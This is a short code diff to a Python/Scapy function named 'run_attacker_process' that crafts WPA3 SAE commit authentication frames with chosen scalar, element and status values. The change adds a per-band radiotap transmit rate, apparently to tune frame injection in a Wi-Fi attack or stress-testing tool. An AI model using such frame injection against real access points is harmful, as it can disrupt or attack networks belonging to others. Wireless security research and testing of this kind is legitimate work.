@@ -797,8 +797,25 @@ def run_attacker_process(
                 f_bytes = gen_f
         commit_status = default_sae_status if status is None else status
         payload = build_sae_payload(gid, s_bytes, f_bytes, pw_id)
+
+        # Force higher legacy TX rates per band (measured in 0.5 Mbps units):
+        # 2.4 GHz valid rates (802.11b/g):
+        #   2=1 Mbps, 4=2 Mbps, 11=5.5 Mbps, 12=6 Mbps, 18=9 Mbps, 22=11 Mbps,
+        #   24=12 Mbps, 36=18 Mbps, 48=24 Mbps, 72=36 Mbps, 96=48 Mbps, 108=54 Mbps
+        # 5 GHz valid rates (802.11a):
+        #   12=6 Mbps, 18=9 Mbps, 24=12 Mbps, 36=18 Mbps,
+        #   48=24 Mbps, 72=36 Mbps, 96=48 Mbps, 108=54 Mbps
+        band_rates = {
+            "2.4GHz": 12,  # 6 Mbps (options: 2, 4, 11, 12, 18, 22, 24, 36, 48, 72, 96, 108)
+            "5GHz": 12,    # 6 Mbps (options: 12, 18, 24, 36, 48, 72, 96, 108)
+        }
+        if band in band_rates:
+            rt = RadioTap(present="Rate", Rate=band_rates[band])
+        else:
+            rt = RadioTap()
+
         return (
-            RadioTap() /
+            rt /
             Dot11(type=0, subtype=11, addr1=bssid, addr2=mac, addr3=bssid) /
             Dot11Auth(algo=3, seqnum=seq, status=commit_status) /
             payload
